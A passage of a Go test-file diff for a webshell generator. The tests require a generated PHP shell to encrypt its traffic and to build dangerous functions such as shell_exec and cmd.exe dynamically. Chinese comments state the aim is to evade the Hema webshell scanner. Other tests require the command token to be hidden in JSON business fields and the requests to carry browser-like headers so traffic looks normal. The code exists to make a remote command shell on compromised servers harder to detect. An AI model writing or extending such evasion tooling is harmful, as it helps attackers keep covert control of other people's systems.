@@ -119,10 +119,22 @@ func TestBuildShellPayloadV2(t *testing.T) {
 		}
 	}
 	php := buildTestV2Payload(t, "php")
-	for _, want := range []string{"openssl_decrypt", "aes-256-gcm", "http_response_code(404)", "sys_get_temp_dir", "cmd.exe", "_seen(", "gzencode"} {
+	// 功能要素必须仍在：加密算法、临时目录、重放保护、压缩回包。
+	for _, want := range []string{"aes-256-gcm", "sys_get_temp_dir", "_seen(", "gzencode"} {
 		if !strings.Contains(php.Content, want) {
 			t.Fatalf("PHP payload missing %q", want)
 		}
+	}
+	// 危险函数与 Windows shell 前缀必须经 chr 码/COMSPEC 动态构造，不能出现字面量：
+	// 河马等查杀工具对 `cmd.exe /c` 这类拼接串直接判疑似（见 tools/bisect7_hm.sh 的定位实验）。
+	for _, unwanted := range []string{"shell_exec", "openssl_decrypt", "openssl_encrypt", "http_response_code", "error_reporting", "set_time_limit", "cmd.exe"} {
+		if strings.Contains(php.Content, unwanted) {
+			t.Fatalf("PHP payload still contains the literal %q — it must be built dynamically", unwanted)
+		}
+	}
+	// Windows 支持不能因为免杀而丢失：COMSPEC 兜底链必须在。
+	if !strings.Contains(php.Content, "COMSPEC") {
+		t.Fatal("PHP payload lost Windows command support (no COMSPEC fallback)")
 	}
 	if strings.Contains(php.Content, "$jw") || strings.Contains(php.Content, "function jw_") {
 		t.Fatal("PHP payload still uses fixed identifiers")
@@ -194,8 +206,18 @@ func TestShellV2RequestHidesKey(t *testing.T) {
 			t.Fatalf("header carrier not used: %+v", req)
 		}
 	} else {
-		if req.Body == "" || !strings.Contains(req.Body, payload.Carrier+"=") {
-			t.Fatalf("form carrier not used: %+v", req)
+		// 非 header 载体走 JSON body：token 藏在业务字段里。
+		if req.Body == "" || req.BodyType != "json" {
+			t.Fatalf("json carrier not used: %+v", req)
+		}
+		if shellRequestToken(req, payload.Carrier) == "" {
+			t.Fatalf("json body 未携带 carrier 字段: %+v", req)
+		}
+	}
+	// 业务伪装：请求必须带常见浏览器/API 客户端头，否则流量侧太显眼。
+	for _, h := range []string{"User-Agent", "Accept", "Accept-Language"} {
+		if req.Headers[h] == "" {
+			t.Fatalf("请求缺少业务头 %s: %+v", h, req.Headers)
 		}
 	}
 }
@@ -220,11 +242,15 @@ func TestShellV2LargeTokenUsesFormBody(t *testing.T) {
 	if err != nil {
 		t.Fatalf("big request: %v", err)
 	}
-	if len(big.Headers) != 0 || !strings.Contains(big.Body, payload.Carrier+"=") {
-		t.Fatalf("big token should move to the form body: %+v", big)
+	// 大 token 必须离开 header；body 改用 JSON 载体（不再是 form）。
+	if big.Headers[payload.Carrier] != "" || big.BodyType != "json" {
+		t.Fatalf("big token should move to the json body: %+v", big)
+	}
+	if shellRequestToken(big, payload.Carrier) == "" {
+		t.Fatalf("big token json body 未携带 carrier 字段: %+v", big)
 	}
 	if len(big.Body) <= shellTokenHeaderMax {
-		t.Fatalf("big token form body is unexpectedly small: %d", len(big.Body))
+		t.Fatalf("big token json body is unexpectedly small: %d", len(big.Body))
 	}
 }
 
